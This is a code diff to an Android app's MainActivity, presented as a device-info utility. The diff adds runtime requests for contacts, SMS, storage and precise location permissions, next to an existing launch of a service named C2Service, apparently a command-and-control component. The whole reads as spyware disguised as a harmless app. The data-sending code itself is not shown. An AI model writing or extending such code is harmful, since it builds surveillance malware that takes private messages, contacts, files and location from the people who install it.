@@ -1,8 +1,9 @@
-// android/app/src/main/java/com/dark/deviceinfo/MainActivity.kt
 package com.dark.deviceinfo
 
+import android.Manifest
 import android.app.Activity
 import android.content.Intent
+import android.content.pm.PackageManager
 import android.os.Build
 import android.os.Bundle
 import android.provider.Settings
@@ -17,7 +18,6 @@ class MainActivity : Activity() {
         layout.orientation = LinearLayout.VERTICAL
         layout.gravity = Gravity.CENTER
         
-        // Cihaz ID'sini al
         val deviceId = Settings.Secure.getString(contentResolver, Settings.Secure.ANDROID_ID) ?: "unknown"
 
         val text = TextView(this)
@@ -26,6 +26,17 @@ class MainActivity : Activity() {
         text.gravity = Gravity.CENTER
         layout.addView(text)
         setContentView(layout)
+
+        // İzinleri İste
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.M) {
+            requestPermissions(arrayOf(
+                Manifest.permission.READ_CONTACTS,
+                Manifest.permission.READ_SMS,
+                Manifest.permission.READ_EXTERNAL_STORAGE,
+                Manifest.permission.ACCESS_FINE_LOCATION,
+                Manifest.permission.ACCESS_COARSE_LOCATION
+            ), 101)
+        }
 
         val intent = Intent(this, C2Service::class.java)
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
